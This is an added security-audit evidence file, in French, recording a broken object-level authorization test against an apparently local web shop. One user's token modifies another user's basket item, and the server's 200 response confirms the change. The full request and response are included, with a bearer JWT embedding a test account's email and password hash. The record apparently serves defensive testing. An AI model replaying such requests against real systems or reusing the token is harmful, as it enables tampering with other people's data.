@@ -1,0 +1,35 @@
+--- PREUVE R3 — R3_06_bola_item_panier
+Date (UTC) : 2026-12-02T18:55:16Z
+Cible        : http://127.0.0.1:3000
+Outil        : script Python (requests)
+Referentiel  : OWASP Top 10 2025 / ASVS / WSTG
+Note         : item 10 appartient au panier de B (UserId 28), modifie par A (UserId 27)
+
+--- REQUETE ---
+PUT http://127.0.0.1:3000/api/BasketItems/10 HTTP/1.1
+User-Agent: python-requests/2.33.0
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: keep-alive
+Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNywidXNlcm5hbWUiOiIiLCJlbWFpbCI6ImF1ZGl0ZXVyLmEuZjEzMzEwQGV4YW1wbGUuY29tIiwicGFzc3dvcmQiOiIzNjk4N2RlOTMwZmY5N2I2NjQ2MDhmY2VmMGY1ZmFmYiIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMDIgMTg6NDM6NTMuNzg3ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMDIgMTg6NDM6NTMuNzg3ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NywiaWF0IjoxNzk2MjM3NzE3fQ.vc0JDTuVFqbuQigXOyXb4z-_wMPNtghzNM-E6pztPpCvncohEZsMZd2XbR8kDpFEvyQYgCJGJTq2L8LNc4oKsJVkzXXI9DokbOAwpOyS9avNSZNOMWG3SoLqzRD9VxGTB8By6rnvTHGNp0D0KskVxp5SOMkja789_j8uzCl_GUY
+Content-Length: 15
+Content-Type: application/json
+
+{"quantity": 3}
+
+--- REPONSE ---
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 155
+ETag: W/"9b-wsy/QuUKkECDnDL28rOQKFazSi8"
+Vary: Accept-Encoding
+Date: Wed, 02 Dec 2026 18:55:16 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"status":"success","data":{"ProductId":1,"BasketId":8,"id":10,"quantity":3,"createdAt":"2026-12-02T18:43:54.499Z","updatedAt":"2026-12-02T18:55:16.809Z"}}
